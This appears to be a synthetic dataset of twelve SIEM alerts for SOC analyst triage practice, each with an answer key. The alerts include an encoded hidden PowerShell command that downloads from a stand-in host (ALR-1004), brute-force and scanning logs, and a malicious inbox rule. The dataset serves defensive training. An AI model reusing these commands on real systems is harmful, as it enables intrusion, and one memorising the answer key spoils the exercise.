@@ -1,0 +1,389 @@
+{
+  "metadata": {
+    "description": "Synthetic SIEM alerts for triage practice. No real people, organisations or systems.",
+    "organisation": "Meridian Freight (fictional)",
+    "time_zone": "UTC",
+    "notes": [
+      "External addresses use documentation ranges: 192.0.2.0/24, 198.51.100.0/24, 203.0.113.0/24.",
+      "Domains use the reserved .example suffix and do not resolve.",
+      "The triage_answer block is the answer key. Hide it when practising: jq 'del(.alerts[].triage_answer)' data/sample_alerts.json",
+      "detection.rule_id is null for alerts raised by other products, not by a Sigma rule in this repository."
+    ],
+    "alert_count": 12
+  },
+  "alerts": [
+    {
+      "alert_id": "ALR-1001",
+      "timestamp": "2026-11-16T02:15:20Z",
+      "title": "SSH Brute Force From Single Source",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "60106c16-1192-4901-a49e-7eb98dc5932f",
+        "rule_file": "detections/ssh_brute_force.yml",
+        "mitre_attack": ["T1110.001", "T1110.003"]
+      },
+      "asset": { "host": "bastion-01", "ip": "10.20.1.10", "criticality": "high", "internet_facing": true },
+      "evidence": {
+        "src_ip": "203.0.113.45",
+        "failed_count": 148,
+        "distinct_users": 37,
+        "window_start": "2026-11-16T02:10:00Z",
+        "window_end": "2026-11-16T02:15:00Z",
+        "accepted_login_from_source": false,
+        "sample_events": [
+          "Nov 16 02:10:03 bastion-01 sshd[20411]: Failed password for root from 203.0.113.45 port 51822 ssh2",
+          "Nov 16 02:10:05 bastion-01 sshd[20413]: Failed password for invalid user oracle from 203.0.113.45 port 51830 ssh2",
+          "Nov 16 02:10:07 bastion-01 sshd[20415]: Failed password for invalid user test from 203.0.113.45 port 51844 ssh2"
+        ]
+      },
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-4",
+        "escalate": false,
+        "rationale": "Real password spraying from the internet with no successful login. Block the source and close.",
+        "actions": ["Confirm no Accepted event from the source in the last 24 hours", "Block the IP for 7 days", "Recommend key-only authentication on the bastion"]
+      }
+    },
+    {
+      "alert_id": "ALR-1002",
+      "timestamp": "2026-11-16T03:42:10Z",
+      "title": "SSH Brute Force From Single Source",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "60106c16-1192-4901-a49e-7eb98dc5932f",
+        "rule_file": "detections/ssh_brute_force.yml",
+        "mitre_attack": ["T1110.001"]
+      },
+      "asset": { "host": "app-stg-04", "ip": "10.20.8.24", "criticality": "medium", "internet_facing": true },
+      "evidence": {
+        "src_ip": "198.51.100.88",
+        "failed_count": 61,
+        "distinct_users": 1,
+        "window_start": "2026-11-16T03:35:00Z",
+        "window_end": "2026-11-16T03:40:00Z",
+        "accepted_login_from_source": true,
+        "sample_events": [
+          "Nov 16 03:35:12 app-stg-04 sshd[8120]: Failed password for deploy from 198.51.100.88 port 40112 ssh2",
+          "Nov 16 03:39:51 app-stg-04 sshd[8244]: Failed password for deploy from 198.51.100.88 port 40988 ssh2",
+          "Nov 16 03:39:54 app-stg-04 sshd[8246]: Accepted password for deploy from 198.51.100.88 port 40994 ssh2"
+        ]
+      },
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "The guessed account logged in from the attacking address. Treat the host and the deploy account as compromised.",
+        "actions": ["Isolate app-stg-04", "Disable the deploy account and rotate its keys", "Escalate to Tier 2 immediately"]
+      }
+    },
+    {
+      "alert_id": "ALR-1003",
+      "timestamp": "2026-11-16T06:05:31Z",
+      "title": "SSH Brute Force From Single Source",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "60106c16-1192-4901-a49e-7eb98dc5932f",
+        "rule_file": "detections/ssh_brute_force.yml",
+        "mitre_attack": ["T1110.001"]
+      },
+      "asset": { "host": "db-prod-02", "ip": "10.20.5.12", "criticality": "high", "internet_facing": false },
+      "evidence": {
+        "src_ip": "10.20.4.15",
+        "src_host": "backup-01",
+        "failed_count": 25,
+        "distinct_users": 1,
+        "window_start": "2026-11-16T06:00:00Z",
+        "window_end": "2026-11-16T06:05:00Z",
+        "accepted_login_from_source": false,
+        "context": "svc-backup password was rotated on 2026-11-15 under change CHG-2291. Failures arrive every 12 seconds, the job's retry interval.",
+        "sample_events": [
+          "Nov 16 06:00:02 db-prod-02 sshd[1190]: Failed password for svc-backup from 10.20.4.15 port 38820 ssh2",
+          "Nov 16 06:00:14 db-prod-02 sshd[1192]: Failed password for svc-backup from 10.20.4.15 port 38824 ssh2"
+        ]
+      },
+      "triage_answer": {
+        "disposition": "false_positive",
+        "final_severity": "none",
+        "escalate": false,
+        "rationale": "The backup job still uses the old password. One account, one known host, fixed interval, and a matching change record.",
+        "actions": ["Confirm with the backup owner", "Open a ticket to update the stored credential", "Do not suppress the source host"]
+      }
+    },
+    {
+      "alert_id": "ALR-1004",
+      "timestamp": "2026-11-16T10:22:47Z",
+      "title": "Suspicious Encoded PowerShell Execution",
+      "severity": "high",
+      "status": "new",
+      "detection": {
+        "rule_id": "82deff90-31f9-4348-8d03-4a475c312b90",
+        "rule_file": "detections/suspicious_encoded_powershell.yml",
+        "mitre_attack": ["T1059.001", "T1027.010"]
+      },
+      "asset": { "host": "WS-SALES-117", "ip": "10.30.12.117", "criticality": "medium", "internet_facing": false },
+      "evidence": {
+        "User": "MERIDIAN\\t.okafor",
+        "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "PowerShell.EXE",
+        "CommandLine": "powershell.exe -NoProfile -WindowStyle Hidden -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGUAeABhAG0AcABsAGUALwByAGUAYQBkAG0AZQAuAHQAeAB0ACAALQBPAHUAdABGAGkAbABlACAAJABlAG4AdgA6AFQARQBNAFAAXAByAGUAYQBkAG0AZQAuAHQAeAB0AA=="
+      },
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "Word started a hidden PowerShell window that downloads a file. Office has no normal reason to do this.",
+        "actions": ["Isolate WS-SALES-117", "Preserve the Word document and the downloaded file", "Search for cdn-update.example across all hosts", "Escalate to Tier 2 immediately"]
+      }
+    },
+    {
+      "alert_id": "ALR-1005",
+      "timestamp": "2026-11-16T12:00:04Z",
+      "title": "Suspicious Encoded PowerShell Execution",
+      "severity": "high",
+      "status": "new",
+      "detection": {
+        "rule_id": "82deff90-31f9-4348-8d03-4a475c312b90",
+        "rule_file": "detections/suspicious_encoded_powershell.yml",
+        "mitre_attack": ["T1059.001", "T1027.010"]
+      },
+      "asset": { "host": "SRV-FILE-03", "ip": "10.20.6.33", "criticality": "high", "internet_facing": false },
+      "evidence": {
+        "User": "NT AUTHORITY\\SYSTEM",
+        "ParentImage": "C:\\Program Files\\ExampleRMM\\agent.exe",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "PowerShell.EXE",
+        "CommandLine": "powershell.exe -NonInteractive -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAfAAgAFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0ACAAUwB0AGEAdAB1AHMAIAAtAGUAcQAgACcAUwB0AG8AcABwAGUAZAAnACAAfAAgAEUAeABwAG8AcgB0AC0AQwBzAHYAIABDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABSAE0ATQBcAHMAdgBjAC4AYwBzAHYA",
+        "context": "Identical command seen on 212 servers at 12:00 every day for 90 days. Parent binary is signed by the RMM vendor."
+      },
+      "triage_answer": {
+        "disposition": "false_positive",
+        "final_severity": "none",
+        "escalate": false,
+        "rationale": "The decoded command exports a list of stopped services. It is scheduled, widespread and comes from the approved RMM agent.",
+        "actions": ["Record the decoded command in the ticket", "Send a tuning request that filters on full parent path plus this command line"]
+      }
+    },
+    {
+      "alert_id": "ALR-1006",
+      "timestamp": "2026-11-16T14:37:19Z",
+      "title": "Suspicious Encoded PowerShell Execution",
+      "severity": "high",
+      "status": "new",
+      "detection": {
+        "rule_id": "82deff90-31f9-4348-8d03-4a475c312b90",
+        "rule_file": "detections/suspicious_encoded_powershell.yml",
+        "mitre_attack": ["T1059.001", "T1027.010"]
+      },
+      "asset": { "host": "WS-IT-009", "ip": "10.30.2.9", "criticality": "medium", "internet_facing": false },
+      "evidence": {
+        "User": "MERIDIAN\\pentest01",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "OriginalFileName": "pwsh.dll",
+        "CommandLine": "pwsh.exe -e RwBlAHQALQBMAG8AYwBhAGwARwByAG8AdQBwAE0AZQBtAGIAZQByACAALQBHAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMA",
+        "context": "Authorised internal penetration test PT-2026-04 covers this host and account from 2026-11-16 to 2026-11-20."
+      },
+      "triage_answer": {
+        "disposition": "benign_true_positive",
+        "final_severity": "none",
+        "escalate": false,
+        "rationale": "The rule worked and the behaviour is real, but it is authorised. This is not a false positive and needs no tuning.",
+        "actions": ["Confirm scope with the test lead by phone, not by replying to the alert", "Link the ticket to PT-2026-04", "Keep the rule active for the test period"]
+      }
+    },
+    {
+      "alert_id": "ALR-1007",
+      "timestamp": "2026-11-16T19:20:44Z",
+      "title": "Web Directory Enumeration Spike",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "30d85d3d-d5a7-4d50-83c2-7053b7f2ef00",
+        "rule_file": "detections/web_directory_enumeration_spike.yml",
+        "mitre_attack": ["T1595.003"]
+      },
+      "asset": { "host": "web-prod-01", "ip": "10.20.2.21", "criticality": "high", "internet_facing": true },
+      "evidence": {
+        "c-ip": "203.0.113.150",
+        "cs-host": "www.meridianfreight.example",
+        "cs-user-agent": "gobuster/3.6",
+        "distinct_missing_paths": 1240,
+        "window_start": "2026-11-16T19:15:00Z",
+        "window_end": "2026-11-16T19:20:00Z",
+        "successful_sensitive_paths": [],
+        "sample_events": [
+          { "cs-method": "GET", "cs-uri-stem": "/admin", "sc-status": 404 },
+          { "cs-method": "GET", "cs-uri-stem": "/.git/config", "sc-status": 403 },
+          { "cs-method": "GET", "cs-uri-stem": "/backup.zip", "sc-status": 404 }
+        ]
+      },
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-4",
+        "escalate": false,
+        "rationale": "Real scanning with nothing sensitive returned. Routine internet noise once the 200 responses have been checked.",
+        "actions": ["Check every 200 response sent to this IP", "Block or rate-limit the IP at the WAF", "Close with notes"]
+      }
+    },
+    {
+      "alert_id": "ALR-1008",
+      "timestamp": "2026-11-16T21:50:12Z",
+      "title": "Web Directory Enumeration Spike",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "30d85d3d-d5a7-4d50-83c2-7053b7f2ef00",
+        "rule_file": "detections/web_directory_enumeration_spike.yml",
+        "mitre_attack": ["T1595.003"]
+      },
+      "asset": { "host": "web-legacy-02", "ip": "10.20.2.45", "criticality": "medium", "internet_facing": true },
+      "evidence": {
+        "c-ip": "198.51.100.201",
+        "cs-host": "tracking.meridianfreight.example",
+        "cs-user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+        "distinct_missing_paths": 386,
+        "window_start": "2026-11-16T21:45:00Z",
+        "window_end": "2026-11-16T21:50:00Z",
+        "successful_sensitive_paths": ["/old/db_backup.sql"],
+        "sample_events": [
+          { "cs-method": "GET", "cs-uri-stem": "/old/config.bak", "sc-status": 404 },
+          { "cs-method": "GET", "cs-uri-stem": "/old/db.sql", "sc-status": 404 },
+          { "cs-method": "GET", "cs-uri-stem": "/old/db_backup.sql", "sc-status": 200, "sc-bytes": 48211934 }
+        ]
+      },
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "The scan found and downloaded a 48 MB database backup. This is a probable data exposure, not just scanning.",
+        "actions": ["Remove public access to the file and keep a copy as evidence", "Block the IP", "Escalate to Tier 2 and notify the data owner"]
+      }
+    },
+    {
+      "alert_id": "ALR-1009",
+      "timestamp": "2026-11-17T08:05:27Z",
+      "title": "Web Directory Enumeration Spike",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": "30d85d3d-d5a7-4d50-83c2-7053b7f2ef00",
+        "rule_file": "detections/web_directory_enumeration_spike.yml",
+        "mitre_attack": ["T1595.003"]
+      },
+      "asset": { "host": "web-prod-01", "ip": "10.20.2.21", "criticality": "high", "internet_facing": true },
+      "evidence": {
+        "c-ip": "192.0.2.77",
+        "cs-host": "www.meridianfreight.example",
+        "cs-user-agent": "ExampleSearchBot/2.1",
+        "distinct_missing_paths": 62,
+        "window_start": "2026-11-17T08:00:00Z",
+        "window_end": "2026-11-17T08:05:00Z",
+        "successful_sensitive_paths": [],
+        "context": "Blog URLs changed on 2026-11-16 under change CHG-2304. Reverse and forward DNS confirm the crawler. All paths match the old /blog/ sitemap.",
+        "sample_events": [
+          { "cs-method": "GET", "cs-uri-stem": "/blog/2024/customs-guide", "sc-status": 404 },
+          { "cs-method": "GET", "cs-uri-stem": "/blog/2024/port-delays", "sc-status": 404 }
+        ]
+      },
+      "triage_answer": {
+        "disposition": "false_positive",
+        "final_severity": "none",
+        "escalate": false,
+        "rationale": "A DNS-verified crawler is requesting real old URLs after a site change. The paths are not from a wordlist.",
+        "actions": ["Ask the web team to add redirects", "Do not exclude by User-Agent"]
+      }
+    },
+    {
+      "alert_id": "ALR-1010",
+      "timestamp": "2026-11-17T09:47:00Z",
+      "title": "Atypical Sign-In: New Network And New Device",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": null,
+        "rule_file": null,
+        "source": "identity_provider",
+        "mitre_attack": ["T1078.004", "T1539"]
+      },
+      "asset": { "account": "j.rahman@meridianfreight.example", "department": "Accounts Payable", "criticality": "high" },
+      "evidence": {
+        "src_ip": "198.51.100.23",
+        "session_first_seen_ip": "203.0.113.77",
+        "mfa_result": "satisfied_by_existing_session",
+        "device_compliant": false,
+        "previous_sign_ins_from_network": 0
+      },
+      "related_incident": "INC-2026-1117",
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "One session moved between two unfamiliar networks minutes after sign-in. MFA was not prompted again, which points to a stolen session token.",
+        "actions": ["Disable the account and revoke all sessions", "Check inbox rules and sent mail", "Escalate to Tier 2 immediately"]
+      }
+    },
+    {
+      "alert_id": "ALR-1011",
+      "timestamp": "2026-11-17T10:31:00Z",
+      "title": "User-Reported Phishing Email",
+      "severity": "medium",
+      "status": "new",
+      "detection": {
+        "rule_id": null,
+        "rule_file": null,
+        "source": "report_phish_button",
+        "mitre_attack": ["T1534"]
+      },
+      "asset": { "account": "s.haque@meridianfreight.example", "department": "Operations", "criticality": "medium" },
+      "evidence": {
+        "sender": "j.rahman@meridianfreight.example",
+        "subject": "Shared: Q4 carrier rate sheet",
+        "url": "https://docs-view-portal.example/r/q4",
+        "recipients": 9,
+        "reporter_comment": "Odd message from a colleague. I called him and he did not send it."
+      },
+      "related_incident": "INC-2026-1117",
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "Phishing sent from a real internal mailbox means that account is compromised.",
+        "actions": ["Link to ALR-1010", "Contain the sender account", "Purge the message from all recipients"]
+      }
+    },
+    {
+      "alert_id": "ALR-1012",
+      "timestamp": "2026-11-17T10:34:00Z",
+      "title": "Suspicious Inbox Rule Created",
+      "severity": "high",
+      "status": "new",
+      "detection": {
+        "rule_id": null,
+        "rule_file": null,
+        "source": "mail_audit_log",
+        "mitre_attack": ["T1564.008"]
+      },
+      "asset": { "account": "j.rahman@meridianfreight.example", "department": "Accounts Payable", "criticality": "high" },
+      "evidence": {
+        "src_ip": "198.51.100.23",
+        "rule_name": ".",
+        "conditions": ["subject or body contains: invoice, payment, phish, hacked"],
+        "actions": ["mark as read", "move to RSS Feeds"],
+        "event_time": "2026-11-17T09:52:00Z",
+        "ingestion_delay_minutes": 42
+      },
+      "related_incident": "INC-2026-1117",
+      "triage_answer": {
+        "disposition": "true_positive",
+        "final_severity": "SEV-2",
+        "escalate": true,
+        "rationale": "A one-character rule name that hides finance and security messages is typical of business email compromise.",
+        "actions": ["Export the rule as evidence, then remove it", "Link to ALR-1010 and ALR-1011", "Escalate to Tier 2 immediately"]
+      }
+    }
+  ]
+}
